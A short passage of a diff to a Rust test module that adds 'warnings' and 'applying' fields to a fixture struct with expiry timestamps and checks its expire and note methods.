+            warnings: Vec::new(),
             created: 1000,
             expires: 2000,
             result: None,
@@ -1114,6 +1726,7 @@ mod tests {
             preview_hash: String::new(),
             basis_revision: 1,
             reported: false,
+            applying: None,
         };
         assert!(p.note().is_none());
         assert!(!p.expire(1999) && p.open());
